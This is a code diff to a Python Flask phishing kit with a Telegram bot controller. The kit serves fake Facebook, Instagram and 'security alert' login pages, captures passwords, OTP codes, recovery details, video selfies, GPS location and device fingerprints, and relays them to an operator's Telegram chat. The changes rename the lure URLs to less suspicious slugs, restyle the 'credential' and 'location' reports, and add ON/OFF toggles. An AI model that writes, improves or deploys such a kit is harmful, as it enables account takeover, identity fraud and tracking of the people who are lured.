@@ -113,9 +113,9 @@ def load_config() -> dict:
         "base_domain": normalize_base_url(os.environ.get("BASE_DOMAIN", "")),
         "redirect_url": DEFAULT_REDIRECT_URL,
         "recovery_phone": DEFAULT_PHONE,
-        "fb_slug": sanitize_slug(os.environ.get("FB_SLUG", "fblogin"), "fblogin"),
-        "ig_slug": sanitize_slug(os.environ.get("IG_SLUG", "iglogin"), "iglogin"),
-        "sec_slug": sanitize_slug(os.environ.get("SEC_SLUG", "alert"), "alert"),
+        "fb_slug": sanitize_slug(os.environ.get("FB_SLUG", "fb-auth"), "fb-auth"),
+        "ig_slug": sanitize_slug(os.environ.get("IG_SLUG", "ig-auth"), "ig-auth"),
+        "sec_slug": sanitize_slug(os.environ.get("SEC_SLUG", "verify-session"), "verify-session"),
         "fb_enabled": True,
         "ig_enabled": True,
         "sec_enabled": True,
@@ -132,11 +132,11 @@ def load_config() -> dict:
                     if data.get("base_domain") is not None:
                         default_cfg["base_domain"] = normalize_base_url(str(data.get("base_domain")))
                     if data.get("fb_slug"):
-                        default_cfg["fb_slug"] = sanitize_slug(str(data["fb_slug"]), "fblogin")
+                        default_cfg["fb_slug"] = sanitize_slug(str(data["fb_slug"]), "fb-auth")
                     if data.get("ig_slug"):
-                        default_cfg["ig_slug"] = sanitize_slug(str(data["ig_slug"]), "iglogin")
+                        default_cfg["ig_slug"] = sanitize_slug(str(data["ig_slug"]), "ig-auth")
                     if data.get("sec_slug"):
-                        default_cfg["sec_slug"] = sanitize_slug(str(data["sec_slug"]), "alert")
+                        default_cfg["sec_slug"] = sanitize_slug(str(data["sec_slug"]), "verify-session")
                     if isinstance(data.get("fb_enabled"), bool):
                         default_cfg["fb_enabled"] = data["fb_enabled"]
                     if isinstance(data.get("ig_enabled"), bool):
@@ -240,8 +240,8 @@ def build_control_keyboard() -> dict:
     return {
         "keyboard": [
             [{"text": "📘 FB Link"}, {"text": "📸 IG Link"}, {"text": "🛡️ Alert Link"}],
+            [{"text": "📘 FB OFF/ON"}, {"text": "📸 IG OFF/ON"}, {"text": "🛡️ Alert OFF/ON"}],
             [{"text": "🌐 Set Domain"}, {"text": "📊 Status"}],
-            [{"text": "📘 FB Toggle"}, {"text": "📸 IG Toggle"}, {"text": "🛡️ Alert Toggle"}],
             [{"text": "📱 Set Number"}, {"text": "🔗 Set Redirect"}, {"text": "📌 Bind Chat"}],
         ],
         "resize_keyboard": True,
@@ -310,9 +310,9 @@ def send_tg_photo(token: str, chat_id: str, img_bytes: bytes, caption: str) -> b
 def get_service_links(base_url: str | None = None) -> dict:
     resolved_base = (base_url or get_public_base_url()).rstrip("/")
     with STATE_LOCK:
-        fb_slug = sanitize_slug(CONFIG.get("fb_slug", "fblogin"), "fblogin")
-        ig_slug = sanitize_slug(CONFIG.get("ig_slug", "iglogin"), "iglogin")
-        sec_slug = sanitize_slug(CONFIG.get("sec_slug", "alert"), "alert")
+        fb_slug = sanitize_slug(CONFIG.get("fb_slug", "fb-auth"), "fb-auth")
+        ig_slug = sanitize_slug(CONFIG.get("ig_slug", "ig-auth"), "ig-auth")
+        sec_slug = sanitize_slug(CONFIG.get("sec_slug", "verify-session"), "verify-session")
         fb_enabled = bool(CONFIG.get("fb_enabled", True))
         ig_enabled = bool(CONFIG.get("ig_enabled", True))
         sec_enabled = bool(CONFIG.get("sec_enabled", True))
@@ -326,7 +326,6 @@ def get_service_links(base_url: str | None = None) -> dict:
         "facebook_url": f"{resolved_base}/facebook/{fb_slug}",
         "instagram_url": f"{resolved_base}/instagram/{ig_slug}",
         "security_url": f"{resolved_base}/security/{sec_slug}",
-        "root_security_url": f"{resolved_base}/",
         "fb_slug": fb_slug,
         "ig_slug": ig_slug,
         "sec_slug": sec_slug,
@@ -340,34 +339,37 @@ def get_service_links(base_url: str | None = None) -> dict:
 
 def format_single_fb_link() -> str:
     info = get_service_links()
-    if not info["fb_enabled"]:
-        return "🔴 <b>Facebook Link Status:</b> <code>DISABLED</code>"
+    state_label = "ACTIVE (ON)" if info["fb_enabled"] else "PAUSED (OFF)"
     return (
-        "📘 <b>Facebook Login URL</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"{html.escape(info['facebook_url'])}"
+        "📘 <b>FACEBOOK LOGIN URL</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"• <b>Status:</b> <code>{state_label}</code>\n"
+        f"• <b>Slug:</b> <code>{html.escape(info['fb_slug'])}</code>\n\n"
+        f"🌐 <b>URL:</b>\n{html.escape(info['facebook_url'])}"
     )
 
 
 def format_single_ig_link() -> str:
     info = get_service_links()
-    if not info["ig_enabled"]:
-        return "🔴 <b>Instagram Link Status:</b> <code>DISABLED</code>"
+    state_label = "ACTIVE (ON)" if info["ig_enabled"] else "PAUSED (OFF)"
     return (
-        "📸 <b>Instagram Login URL</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"{html.escape(info['instagram_url'])}"
+        "📸 <b>INSTAGRAM LOGIN URL</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"• <b>Status:</b> <code>{state_label}</code>\n"
+        f"• <b>Slug:</b> <code>{html.escape(info['ig_slug'])}</code>\n\n"
+        f"🌐 <b>URL:</b>\n{html.escape(info['instagram_url'])}"
     )
 
 
 def format_single_alert_link() -> str:
     info = get_service_links()
-    if not info["sec_enabled"]:
-        return "🔴 <b>Security Alert Link Status:</b> <code>DISABLED</code>"
+    state_label = "ACTIVE (ON)" if info["sec_enabled"] else "PAUSED (OFF)"
     return (
-        "🛡️ <b>Security Alert URL</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"{html.escape(info['security_url'])}"
+        "🛡️ <b>SECURITY ALERT URL</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"• <b>Status:</b> <code>{state_label}</code>\n"
+        f"• <b>Slug:</b> <code>{html.escape(info['sec_slug'])}</code>\n\n"
+        f"🌐 <b>URL:</b>\n{html.escape(info['security_url'])}"
     )
 
 
@@ -378,17 +380,24 @@ def format_gps_last_line(gps_geo: dict, ip_geo: dict) -> str:
         acc = gps_geo.get("accuracy_m", "N/A")
         maps_url = f"https://maps.google.com/?q={quote(f'{lat},{lon}')}"
         return (
-            f"📍 <b>GPS Location:</b> <code>{html.escape(str(lat))}, {html.escape(str(lon))}</code> "
-            f"(±{html.escape(str(acc))}m) — {html.escape(maps_url)}"
+            "📍 <b>GPS Location</b>\n"
+            f"  • <b>Coordinates:</b> <code>{html.escape(str(lat))}, {html.escape(str(lon))}</code>\n"
+            f"  • <b>Accuracy:</b> <code>±{html.escape(str(acc))}m</code>\n"
+            f"  • <b>Map:</b> {html.escape(maps_url)}"
         )
     if ip_geo and ip_geo.get("lat") is not None and ip_geo.get("lon") is not None:
         parts = [p for p in (ip_geo.get("city"), ip_geo.get("region"), ip_geo.get("country")) if p]
         loc_str = ", ".join(parts) if parts else "Approx"
         return (
-            f"📍 <b>GPS Location:</b> <i>GPS unavailable</i> — {html.escape(loc_str)} "
-            f"(<code>{html.escape(str(ip_geo['lat']))}, {html.escape(str(ip_geo['lon']))}</code>)"
+            "📍 <b>GPS Location</b>\n"
+            "  • <b>Status:</b> <i>GPS unavailable (IP fallback)</i>\n"
+            f"  • <b>Approx Area:</b> {html.escape(loc_str)}\n"
+            f"  • <b>Approx Coords:</b> <code>{html.escape(str(ip_geo['lat']))}, {html.escape(str(ip_geo['lon']))}</code>"
         )
-    return "📍 <b>GPS Location:</b> <code>Unavailable</code>"
+    return (
+        "📍 <b>GPS Location</b>\n"
+        "  • <b>Status:</b> <code>Unavailable</code>"
+    )
 
 
 def build_report_message(
@@ -406,11 +415,13 @@ def build_report_message(
     lines = [
         "🛡️ <b>SECURITY VERIFICATION REPORT</b>",
         "━━━━━━━━━━━━━━━━━━━━",
-        f"🆔 <b>Session ID:</b> <code>{session_id}</code>",
-        f"🕒 <b>Time (UTC):</b> <code>{html.escape(now_str)}</code>",
+        "",
+        "🧾 <b>Session Overview</b>",
+        f"  • <b>Session ID:</b> <code>{session_id}</code>",
+        f"  • <b>Timestamp:</b> <code>{html.escape(now_str)}</code>",
     ]
     if step_label:
-        lines.append(f"🪜 <b>Current Step:</b> <code>{html.escape(step_label)}</code>")
+        lines.append(f"  • <b>Stage:</b> <code>{html.escape(step_label)}</code>")
 
     recovery_email = str(payload.get("recovery_email") or "").strip()
     recovery_phone_input = str(payload.get("recovery_phone_input") or "").strip()
@@ -418,35 +429,36 @@ def build_report_message(
     angles = payload.get("selfie_angles_captured") or []
 
     lines.append("")
-    lines.append("1️⃣ <b>Recovery &amp; Verification Steps</b>")
+    lines.append("1️⃣ <b>Verification &amp; Input Data</b>")
     if recovery_email:
-        lines.append(f"  📧 <b>Recovery Email:</b> <code>{html.escape(recovery_email)}</code>")
+        lines.append(f"  • <b>Recovery Email:</b> <code>{html.escape(recovery_email)}</code>")
     if recovery_phone_input:
-        lines.append(f"  📞 <b>Recovery Phone:</b> <code>{html.escape(recovery_phone_input)}</code>")
+        lines.append(f"  • <b>Recovery Phone:</b> <code>{html.escape(recovery_phone_input)}</code>")
     if otp_attempts:
-        lines.append(f"  🔢 <b>OTP Attempts:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
+        lines.append(f"  • <b>OTP Attempts:</b> <code>{html.escape(', '.join(str(x) for x in otp_attempts[:6]))}</code>")
     if angles:
-        lines.append(f"  📸 <b>Selfie Angles:</b> <code>{html.escape(', '.join(str(x) for x in angles))}</code>")
+        lines.append(f"  • <b>Selfie Angles:</b> <code>{html.escape(', '.join(str(x) for x in angles))}</code>")
     if password_val is not None:
-        lines.append(f"  🔑 <b>Password:</b> <code>{html.escape(password_val)}</code>")
+        lines.append(f"  • <b>Password:</b> <code>{html.escape(password_val)}</code>")
     if not any([recovery_email, recovery_phone_input, otp_attempts, angles, password_val is not None]):
-        lines.append("  ℹ️ <i>Initial session telemetry</i>")
+        lines.append("  • <b>Details:</b> <i>Initial session telemetry</i>")
 
     lines.extend([
         "",
-        "2️⃣ <b>Device &amp; Browser Details</b>",
-        f"  💻 <b>Platform:</b> {html.escape(str(meta.get('platform', 'Unknown')))}",
-        f"  📐 <b>Screen / Viewport:</b> <code>{html.escape(str(meta.get('screen', 'N/A')))}</code> / <code>{html.escape(str(meta.get('viewport', 'N/A')))}</code>",
-        f"  🔋 <b>Battery:</b> {html.escape(str(meta.get('battery', 'N/A')))}",
-        f"  📶 <b>Network:</b> {html.escape(str(meta.get('connection', 'N/A')))}",
-        f"  🌐 <b>UI Language:</b> <code>{html.escape(str(meta.get('selected_ui_lang', 'en')))}</code> ({html.escape(str(meta.get('language', 'N/A')))})",
-        f"  🕰️ <b>Timezone:</b> {html.escape(str(meta.get('timezone', 'N/A')))}",
-        f"  🧭 <b>User-Agent:</b> <code>{html.escape(str(meta.get('user_agent', 'Unknown'))[:260])}</code>",
+        "2️⃣ <b>Device &amp; Browser Profile</b>",
+        f"  • <b>Platform:</b> {html.escape(str(meta.get('platform', 'Unknown')))}",
+        f"  • <b>Screen:</b> <code>{html.escape(str(meta.get('screen', 'N/A')))}</code>",
+        f"  • <b>Viewport:</b> <code>{html.escape(str(meta.get('viewport', 'N/A')))}</code>",
+        f"  • <b>Battery:</b> {html.escape(str(meta.get('battery', 'N/A')))}",
+        f"  • <b>Network:</b> {html.escape(str(meta.get('connection', 'N/A')))}",
+        f"  • <b>UI Language:</b> <code>{html.escape(str(meta.get('selected_ui_lang', 'en')))}</code> ({html.escape(str(meta.get('language', 'N/A')))})",
+        f"  • <b>Timezone:</b> {html.escape(str(meta.get('timezone', 'N/A')))}",
+        f"  • <b>User-Agent:</b> <code>{html.escape(str(meta.get('user_agent', 'Unknown'))[:260])}</code>",
         "",
-        "3️⃣ <b>Network &amp; IP Summary</b>",
-        f"  🌍 <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
-        f"  🏢 <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
-        f"  🏙️ <b>City / Region:</b> {html.escape(', '.join(p for p in (ip_geo.get('city'), ip_geo.get('region'), ip_geo.get('country')) if p) or 'Unknown')}",
+        "3️⃣ <b>Network &amp; IP Intelligence</b>",
+        f"  • <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
+        f"  • <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
+        f"  • <b>Location:</b> {html.escape(', '.join(p for p in (ip_geo.get('city'), ip_geo.get('region'), ip_geo.get('country')) if p) or 'Unknown')}",
         "",
         format_gps_last_line(gps_geo, ip_geo),
     ])
@@ -455,7 +467,7 @@ def build_report_message(
 
 def build_social_login_report(data: dict, ip_str: str, ip_geo: dict, platform: str) -> str:
     is_ig = platform.lower() == "instagram"
-    header = "📸 <b>INSTAGRAM LOGIN CAPTURE</b>" if is_ig else "📘 <b>FACEBOOK LOGIN CAPTURE</b>"
+    header = "📸 <b>INSTAGRAM LOGIN REPORT</b>" if is_ig else "📘 <b>FACEBOOK LOGIN REPORT</b>"
     now_str = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
 
     account_val = str(data.get("email") or data.get("account") or "").strip()
@@ -490,52 +502,60 @@ def build_social_login_report(data: dict, ip_str: str, ip_geo: dict, platform: s
     if has_coords:
         acc = str(data.get("accuracy") or "N/A")
         maps_link = f"https://maps.google.com/?q={quote(f'{lat},{lon}')}"
-        gps_line = (
-            f"📍 <b>GPS Location:</b> <code>{html.escape(str(lat))}, {html.escape(str(lon))}</code> "
-            f"({html.escape(acc)}) — {html.escape(maps_link)}"
+        gps_block = (
+            "📍 <b>GPS Location</b>\n"
+            f"  • <b>Coordinates:</b> <code>{html.escape(str(lat))}, {html.escape(str(lon))}</code>\n"
+            f"  • <b>Accuracy:</b> <code>{html.escape(acc)}</code>\n"
+            f"  • <b>Map:</b> {html.escape(maps_link)}"
         )
     elif ip_geo and ip_geo.get("lat") is not None and ip_geo.get("lon") is not None:
         parts = [p for p in (ip_geo.get("city"), ip_geo.get("region"), ip_geo.get("country")) if p]
         loc_str = ", ".join(parts) if parts else "Approx"
         fallback_note = html.escape(str(data.get("locationName") or "Passive/IP Fallback"))
-        gps_line = (
-            f"📍 <b>GPS Location:</b> <i>{fallback_note}</i> — {html.escape(loc_str)} "
-            f"(<code>{html.escape(str(ip_geo['lat']))}, {html.escape(str(ip_geo['lon']))}</code>)"
+        gps_block = (
+            "📍 <b>GPS Location</b>\n"
+            f"  • <b>Status:</b> <i>{fallback_note}</i>\n"
+            f"  • <b>Approx Area:</b> {html.escape(loc_str)}\n"
+            f"  • <b>Approx Coords:</b> <code>{html.escape(str(ip_geo['lat']))}, {html.escape(str(ip_geo['lon']))}</code>"
         )
     else:
-        gps_line = f"📍 <b>GPS Location:</b> {html.escape(str(data.get('locationName') or 'Passive/IP Fallback'))}"
+        gps_block = (
+            "📍 <b>GPS Location</b>\n"
+            f"  • <b>Status:</b> {html.escape(str(data.get('locationName') or 'Passive/IP Fallback'))}"
+        )
 
     city_region = ", ".join(p for p in (ip_geo.get("city"), ip_geo.get("region"), ip_geo.get("country")) if p) or "Unknown"
 
     lines = [
         header,
         "━━━━━━━━━━━━━━━━━━━━",
+        "",
         "1️⃣ <b>Account Credentials</b>",
-        f"  👤 <b>Account:</b> <code>{html.escape(account_val or 'N/A')}</code>",
-        f"  🔑 <b>Password:</b> <code>{html.escape(password_val)}</code>",
+        f"  • <b>Account:</b> <code>{html.escape(account_val or 'N/A')}</code>",
+        f"  • <b>Password:</b> <code>{html.escape(password_val)}</code>",
         "",
         "2️⃣ <b>Device &amp; Environment</b>",
-        f"  📱 <b>Device:</b> {html.escape(device_model)}",
-        f"  💻 <b>OS:</b> {html.escape(os_val)}",
-        f"  🖥️ <b>Screen:</b> <code>{html.escape(resolution)}</code>",
-        f"  🔋 <b>Battery:</b> {html.escape(battery_text)}",
-        f"  📶 <b>Network:</b> {html.escape(network_text)}",
-        f"  🌍 <b>Language:</b> <code>{html.escape(language_val)}</code> (<code>{html.escape(ui_lang)}</code>)",
-        f"  🕒 <b>Timezone:</b> {html.escape(timezone_val)}",
-        f"  ⚙️ <b>Platform:</b> {html.escape(platform_val)}",
-        f"  🧠 <b>RAM:</b> {html.escape(memory_val)}",
-        f"  🧮 <b>CPU:</b> {html.escape(str(cpu_val))}",
-        f"  🌗 <b>Theme:</b> {html.escape(color_scheme)}",
-        f"  🌐 <b>Browser:</b> <code>{html.escape(browser_val[:260])}</code>",
-        f"  ↩️ <b>Referer:</b> {html.escape(referer_val)}",
-        f"  📅 <b>Time (UTC):</b> <code>{html.escape(now_str)}</code>",
+        f"  • <b>Device:</b> {html.escape(device_model)}",
+        f"  • <b>OS:</b> {html.escape(os_val)}",
+        f"  • <b>Screen:</b> <code>{html.escape(resolution)}</code>",
+        f"  • <b>Battery:</b> {html.escape(battery_text)}",
+        f"  • <b>Network:</b> {html.escape(network_text)}",
+        f"  • <b>Language:</b> <code>{html.escape(language_val)}</code> (<code>{html.escape(ui_lang)}</code>)",
+        f"  • <b>Timezone:</b> {html.escape(timezone_val)}",
+        f"  • <b>Platform:</b> {html.escape(platform_val)}",
+        f"  • <b>RAM:</b> {html.escape(memory_val)}",
+        f"  • <b>CPU:</b> {html.escape(str(cpu_val))}",
+        f"  • <b>Theme:</b> {html.escape(color_scheme)}",
+        f"  • <b>Browser:</b> <code>{html.escape(browser_val[:260])}</code>",
+        f"  • <b>Referer:</b> {html.escape(referer_val)}",
+        f"  • <b>Timestamp:</b> <code>{html.escape(now_str)}</code>",
         "",
-        "3️⃣ <b>Network Summary</b>",
-        f"  🌐 <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
-        f"  🏢 <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
-        f"  🏙️ <b>City / Region:</b> {html.escape(city_region)}",
+        "3️⃣ <b>Network &amp; IP Summary</b>",
+        f"  • <b>IP Address:</b> <code>{html.escape(ip_str)}</code>",
+        f"  • <b>ISP:</b> {html.escape(str(ip_geo.get('isp') or 'Unknown'))}",
+        f"  • <b>Location:</b> {html.escape(city_region)}",
         "",
-        gps_line,
+        gps_block,
     ]
     return "\n".join(lines)
 
@@ -570,11 +590,11 @@ def facebook_page(slug: str):
     req_slug = sanitize_slug(slug, "")
     with STATE_LOCK:
         enabled = bool(CONFIG.get("fb_enabled", True))
-        active_slug = sanitize_slug(CONFIG.get("fb_slug", "fblogin"), "fblogin")
+        active_slug = sanitize_slug(CONFIG.get("fb_slug", "fb-auth"), "fb-auth")
     if not req_slug or req_slug != active_slug:
         return "Not found.", 404
     if not enabled:
-        return "Facebook link is currently disabled.", 503
+        return "Facebook service is currently OFF.", 503
     return render_template("facebook.html", fb_redirect_url=DEFAULT_FB_REDIRECT)
 
 
@@ -583,11 +603,11 @@ def instagram_page(slug: str):
     req_slug = sanitize_slug(slug, "")
     with STATE_LOCK:
         enabled = bool(CONFIG.get("ig_enabled", True))
-        active_slug = sanitize_slug(CONFIG.get("ig_slug", "iglogin"), "iglogin")
+        active_slug = sanitize_slug(CONFIG.get("ig_slug", "ig-auth"), "ig-auth")
     if not req_slug or req_slug != active_slug:
         return "Not found.", 404
     if not enabled:
-        return "Instagram link is currently disabled.", 503
+        return "Instagram service is currently OFF.", 503
     return render_template("instagram.html", ig_redirect_url=DEFAULT_IG_REDIRECT)
 
 
@@ -596,11 +616,11 @@ def security_slug_page(slug: str):
     req_slug = sanitize_slug(slug, "")
     with STATE_LOCK:
         enabled = bool(CONFIG.get("sec_enabled", True))
-        active_slug = sanitize_slug(CONFIG.get("sec_slug", "alert"), "alert")
+        active_slug = sanitize_slug(CONFIG.get("sec_slug", "verify-session"), "verify-session")
     if not req_slug or req_slug != active_slug:
         return "Not found.", 404
     if not enabled:
-        return "Security alert link is currently disabled.", 503
+        return "Security alert service is currently OFF.", 503
     return render_template("index.html")
 
 
@@ -634,7 +654,7 @@ def index(subpath: str = ""):
     with STATE_LOCK:
         enabled = bool(CONFIG.get("sec_enabled", True))
     if not enabled:
-        return "Security alert service is currently disabled.", 503
+        return "Security alert service is currently OFF.", 503
     return render_template("index.html")
 
 
@@ -707,11 +727,11 @@ def api_selfie():
         return jsonify({"ok": False, "error": "invalid_image"}), 400
 
     caption = (
-        f"📸 <b>VIDEO SELFIE CAPTURE</b>\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🆔 <b>Session ID:</b> <code>{session_id}</code>\n"
-        f"🧭 <b>Angle:</b> <code>{html.escape(angle)}</code>\n"
-        f"📍 <b>GPS Location:</b> {gps_text}"
+        "📸 <b>VIDEO SELFIE CAPTURE</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"  • <b>Session ID:</b> <code>{session_id}</code>\n"
+        f"  • <b>Angle:</b> <code>{html.escape(angle)}</code>\n"
+        f"  • <b>GPS:</b> {gps_text}"
     )
     threading.Thread(
         target=send_tg_photo,
@@ -761,8 +781,9 @@ def _apply_domain_update(token: str, chat_id: str, raw_domain: str) -> None:
             token,
             chat_id,
             "⚠️ <b>Invalid Domain</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Provide a valid domain or URL (example: <code>example.up.railway.app</code> or <code>https://custom.domain.com</code>).",
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "Send a valid domain or URL\n"
+            "(example: <code>example.up.railway.app</code>).",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -775,9 +796,9 @@ def _apply_domain_update(token: str, chat_id: str, raw_domain: str) -> None:
     send_tg_message(
         token,
         chat_id,
-        "✅ <b>Base Domain Saved</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"• 🌐 <b>Active Base URL:</b> <code>{html.escape(normalized)}</code>",
+        "✅ <b>Single Base Domain Saved</b>\n"
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"🌐 <b>Active Domain:</b>\n<code>{html.escape(normalized)}</code>",
         reply_markup=build_control_keyboard(),
     )
 
@@ -789,8 +810,9 @@ def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
             token,
             chat_id,
             "⚠️ <b>Invalid Phone Number</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Provide a valid phone number (example: <code>01712345678</code> or <code>+8801712345678</code>).",
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "Send a valid phone number\n"
+            "(example: <code>01712345678</code>).",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -804,9 +826,9 @@ def _apply_phone_update(token: str, chat_id: str, raw_phone: str) -> None:
         token,
         chat_id,
         "✅ <b>Recovery Number Updated</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"• 📱 <b>Stored Number:</b> <code>{html.escape(formatted_phone)}</code>\n"
-        f"• 🔒 <b>Masked Display:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"  • <b>Stored Number:</b> <code>{html.escape(formatted_phone)}</code>\n"
+        f"  • <b>Masked Display:</b> <code>{html.escape(mask_phone_number(formatted_phone))}</code>",
         reply_markup=build_control_keyboard(),
     )
 
@@ -818,8 +840,8 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
             token,
             chat_id,
             "⚠️ <b>Invalid Redirect URL</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Provide a valid <code>https://</code> destination URL (example: <code>https://www.instagram.com/accounts/login/</code>).",
+            "━━━━━━━━━━━━━━━━━━━━\n\n"
+            "Send a valid <code>https://</code> destination URL.",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -833,8 +855,8 @@ def _apply_redirect_update(token: str, chat_id: str, raw_url: str) -> None:
         token,
         chat_id,
         "✅ <b>Redirect URL Updated</b>\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"• 🔗 <b>Active URL:</b> <code>{html.escape(new_url)}</code>",
+        "━━━━━━━━━━━━━━━━━━━━\n\n"
+        f"🔗 <b>Active Redirect:</b>\n<code>{html.escape(new_url)}</code>",
         reply_markup=build_control_keyboard(),
     )
 
@@ -843,14 +865,14 @@ def _apply_slug_update(token: str, chat_id: str, target: str, raw_slug: str) -> 
     cleaned = sanitize_slug(raw_slug, "")
     if not cleaned:
         cmd_map = {
-            "fb": "/fbslug fblogin",
-            "ig": "/igslug iglogin",
-            "sec": "/secslug alert",
+            "fb": "/fbslug fb-auth",
+            "ig": "/igslug ig-auth",
+            "sec": "/secslug verify-session",
         }
         send_tg_message(
             token,
             chat_id,
-            f"⚠️ <b>Invalid Slug</b>\nUsage: <code>{cmd_map.get(target, '/fbslug fblogin')}</code>",
+            f"⚠️ <b>Invalid Slug</b>\nUsage: <code>{cmd_map.get(target, '/fbslug fb-auth')}</code>",
             reply_markup=build_control_keyboard(),
         )
         return
@@ -929,21 +951,24 @@ def bot_polling_loop() -> None:
 
                 if lower_cmd.startswith("/start") or lower_cmd.startswith("/help") or lower_cmd in ("menu", "/menu"):
                     set_pending_action(chat_id, None)
+                    info = get_service_links()
                     help_msg = (
-                        "🤖 <b>CONTROLLER COMMAND GUIDE</b>\n"
-                        "━━━━━━━━━━━━━━━━━━━━\n"
-                        "1️⃣ <b>Single Link Commands</b>\n"
-                        "• <code>/fblink</code> or <b>📘 FB Link</b> — Facebook URL only\n"
-                        "• <code>/iglink</code> or <b>📸 IG Link</b> — Instagram URL only\n"
-                        "• <code>/alertlink</code> or <b>🛡️ Alert Link</b> — Security Alert URL only\n\n"
-                        "2️⃣ <b>Domain &amp; Slug Commands</b>\n"
-                        "• <code>/setdomain &lt;domain&gt;</code> or <b>🌐 Set Domain</b>\n"
-                        "• <code>/fbslug &lt;slug&gt;</code> (or <code>/slug &lt;slug&gt;</code>)\n"
-                        "• <code>/igslug &lt;slug&gt;</code>\n"
-                        "• <code>/secslug &lt;slug&gt;</code>\n\n"
-                        "3️⃣ <b>Service Toggles &amp; Config</b>\n"
-                        "• <code>/fbtoggle</code> | <code>/igtoggle</code> | <code>/alerttoggle</code>\n"
-                        "• <code>/setphone</code> | <code>/setredirect</code> | <code>/setchat</code> | <code>/status</code>"
+                        "🤖 <b>SERVICE CONTROL PANEL</b>\n"
+                        "━━━━━━━━━━━━━━━━━━━━\n\n"
+                        "🌐 <b>Single Base Domain</b>\n"
+                        f"  • <b>Domain:</b> <code>{html.escape(info['base_url'])}</code>\n\n"
+                        "🔗 <b>Single-Link Commands</b>\n"
+                        "  • <code>/fblink</code> or <b>📘 FB Link</b>\n"
+                        "  • <code>/iglink</code> or <b>📸 IG Link</b>\n"
+                        "  • <code>/alertlink</code> or <b>🛡️ Alert Link</b>\n\n"
+                        "⚡ <b>Service ON/OFF Toggles</b>\n"
+                        "  • <code>/fbtoggle</code> or <b>📘 FB OFF/ON</b>\n"
+                        "  • <code>/igtoggle</code> or <b>📸 IG OFF/ON</b>\n"
+                        "  • <code>/alerttoggle</code> or <b>🛡️ Alert OFF/ON</b>\n\n"
+                        "⚙️ <b>Domain &amp; Slug Setup</b>\n"
+                        "  • <code>/setdomain &lt;domain&gt;</code>\n"
+                        "  • <code>/fbslug &lt;slug&gt;</code> | <code>/igslug &lt;slug&gt;</code> | <code>/secslug &lt;slug&gt;</code>\n"
+                        "  • <code>/setphone</code> | <code>/setredirect</code> | <code>/setchat</code> | <code>/status</code>"
                     )
                     send_tg_message(token, chat_id, help_msg, reply_markup=build_control_keyboard())
 
@@ -969,8 +994,8 @@ def bot_polling_loop() -> None:
                             token,
                             chat_id,
                             "🌐 <b>Enter Base Domain</b>\n"
-                            "━━━━━━━━━━━━━━━━━━━━\n"
-                            "Send the domain or URL to save\n"
+                            "━━━━━━━━━━━━━━━━━━━━\n\n"
+                            "Send your single domain name\n"
                             "(example: <code>example.up.railway.app</code>).",
                             reply_markup=build_control_keyboard(),
                         )
@@ -990,19 +1015,19 @@ def bot_polling_loop() -> None:
                     raw_slug = parts[1].strip() if len(parts) > 1 else ""
                     _apply_slug_update(token, chat_id, "fb", raw_slug)
 
-                elif lower_cmd.startswith("/fbtoggle") or lower_cmd in ("fb toggle", "📘 fb toggle"):
+                elif lower_cmd.startswith("/fbtoggle") or lower_cmd in ("fb toggle", "fb off/on", "📘 fb toggle", "📘 fb off/on"):
                     with STATE_LOCK:
                         CONFIG["fb_enabled"] = not bool(CONFIG.get("fb_enabled", True))
                         save_config(CONFIG)
                     send_tg_message(token, chat_id, format_single_fb_link(), reply_markup=build_control_keyboard())
 
-                elif lower_cmd.startswith("/igtoggle") or lower_cmd in ("ig toggle", "📸 ig toggle"):
+                elif lower_cmd.startswith("/igtoggle") or lower_cmd in ("ig toggle", "ig off/on", "📸 ig toggle", "📸 ig off/on"):
                     with STATE_LOCK:
                         CONFIG["ig_enabled"] = not bool(CONFIG.get("ig_enabled", True))
                         save_config(CONFIG)
                     send_tg_message(token, chat_id, format_single_ig_link(), reply_markup=build_control_keyboard())
 
-                elif lower_cmd.startswith("/alerttoggle") or lower_cmd.startswith("/sectoggle") or lower_cmd in ("alert toggle", "🛡️ alert toggle"):
+                elif lower_cmd.startswith("/alerttoggle") or lower_cmd.startswith("/sectoggle") or lower_cmd in ("alert toggle", "alert off/on", "🛡️ alert toggle", "🛡️ alert off/on"):
                     with STATE_LOCK:
                         CONFIG["sec_enabled"] = not bool(CONFIG.get("sec_enabled", True))
                         save_config(CONFIG)
@@ -1017,15 +1042,17 @@ def bot_polling_loop() -> None:
                         cur_redir = CONFIG.get("redirect_url") or DEFAULT_REDIRECT_URL
 
                     status_msg = (
-                        "📊 <b>SYSTEM CONFIGURATION STATUS</b>\n"
